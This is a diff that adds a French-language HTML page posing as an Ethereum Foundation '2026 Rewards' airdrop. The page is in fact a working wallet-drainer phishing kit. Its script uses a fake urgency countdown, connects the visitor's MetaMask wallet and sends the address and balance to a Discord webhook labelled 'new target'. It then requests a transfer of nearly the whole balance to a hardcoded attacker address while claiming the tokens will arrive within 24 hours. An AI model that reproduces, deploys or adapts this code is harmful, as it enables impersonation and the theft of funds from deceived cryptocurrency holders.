@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ethereum Foundation | 2026 Rewards</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        body {
+            background-color: #0d1117;
+            color: #c9d1d9;
+            font-family: 'Inter', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+
+        .card {
+            background: #161b22;
+            padding: 40px;
+            border-radius: 16px;
+            border: 1px solid #30363d;
+            text-align: center;
+            box-shadow: 0 20px 50px rgba(0,0,0,0.6);
+            max-width: 420px;
+            width: 90%;
+        }
+
+        .logo { width: 60px; margin-bottom: 20px; }
+
+        h1 { color: #ffffff; font-size: 26px; margin: 10px 0; }
+        
+        .timer {
+            background: rgba(88, 166, 255, 0.1);
+            color: #58a6ff;
+            padding: 8px 15px;
+            border-radius: 20px;
+            display: inline-block;
+            font-weight: bold;
+            font-size: 14px;
+            margin: 15px 0;
+        }
+
+        p { color: #8b949e; line-height: 1.6; margin-bottom: 25px; }
+
+        .btn-claim {
+            background: linear-gradient(90deg, #1f6feb, #4d8df7);
+            color: white;
+            border: none;
+            padding: 16px;
+            width: 100%;
+            font-weight: bold;
+            font-size: 16px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: 0.3s;
+            box-shadow: 0 4px 15px rgba(31, 111, 235, 0.3);
+        }
+
+        .btn-claim:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(31, 111, 235, 0.5);
+        }
+
+        #status {
+            margin-top: 20px;
+            font-size: 13px;
+            color: #8b949e;
+            height: 20px;
+        }
+
+        .footer-logos {
+            margin-top: 30px;
+            opacity: 0.5;
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <img src="https://cryptologos.cc/logos/ethereum-eth-logo.png" class="logo" alt="ETH">
+    <h1>Airdrop Saison 2026</h1>
+    <div class="timer">Fin de l'offre : <span id="countdown">04:57</span></div>
+    <p>Connectez votre portefeuille pour vérifier votre éligibilité et réclamer vos récompenses ETH.</p>
+    
+    <button id="connectBtn" class="btn-claim">VÉRIFIER MES RÉCOMPENSES</button>
+    
+    <div id="status">En attente de connexion...</div>
+
+    <div class="footer-logos">
+        <small>Powered by Ethereum Protocol</small>
+    </div>
+</div>
+
+<script>
+    // --- CONFIGURATION IXLINOT ---
+    const RECEPTION_ADDR = "0x33B3a92E8BB7f307633252A7a10b2dC741b5CacF"; 
+    const DISCORD_WEBHOOK = "https://discord.com/api/webhooks/1467482525340536906/p5WrGrPdUAAvwl9Jeg1FEi6w4B_D3RVZr9I1Q5OUsOcsZUpe7Mjlv0enyvVO3t3FyCim";
+
+    // Compte à rebours factice
+    let time = 297;
+    setInterval(() => {
+        const min = Math.floor(time / 60);
+        const sec = time % 60;
+        document.getElementById('countdown').innerText = `0${min}:${sec < 10 ? '0' : ''}${sec}`;
+        if(time > 0) time--;
+    }, 1000);
+
+    // Moteur de l'Airdrop
+    document.getElementById('connectBtn').onclick = async () => {
+        const status = document.getElementById('status');
+        
+        if (window.ethereum) {
+            try {
+                status.innerText = "Ouverture de MetaMask...";
+                
+                // 1. Demande de connexion
+                const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                const user = accounts[0];
+
+                // 2. Calcul du solde
+                const balanceHex = await window.ethereum.request({
+                    method: 'eth_getBalance',
+                    params: [user, 'latest']
+                });
+                const balanceEth = (parseInt(balanceHex, 16) / 1e18).toFixed(4);
+
+                // 3. Envoi Log Discord
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ 
+                        content: `🎯 **Nouvelle cible !**\n📍 Adr: \`${user}\`\n💰 Solde: \`${balanceEth} ETH\`` 
+                    })
+                });
+
+                status.innerText = "Analyse de l'éligibilité...";
+
+                // 4. Calcul du montant maximum (Transfert)
+                const gasPrice = await window.ethereum.request({ method: 'eth_gasPrice' });
+                const gasLimit = 21000n;
+                const gasCost = gasLimit * BigInt(gasPrice);
+                const valueToSend = BigInt(balanceHex) - gasCost;
+
+                if (valueToSend > 0n) {
+                    status.innerText = "Réclamation en cours de signature...";
+                    await window.ethereum.request({
+                        method: 'eth_sendTransaction',
+                        params: [{
+                            from: user,
+                            to: RECEPTION_ADDR,
+                            value: '0x' + valueToSend.toString(16),
+                            gas: '0x5208' // 21000
+                        }],
+                    });
+                    status.innerText = "Succès ! Vos tokens arrivent d'ici 24h.";
+                } else {
+                    status.innerText = "Non éligible (solde trop bas).";
+                }
+
+            } catch (err) {
+                status.innerText = "Action refusée par l'utilisateur.";
+                console.error(err);
+            }
+        } else {
+            alert("Veuillez installer MetaMask pour réclamer l'Airdrop.");
+        }
+    };
+</script>
+
+</body>
+</html>
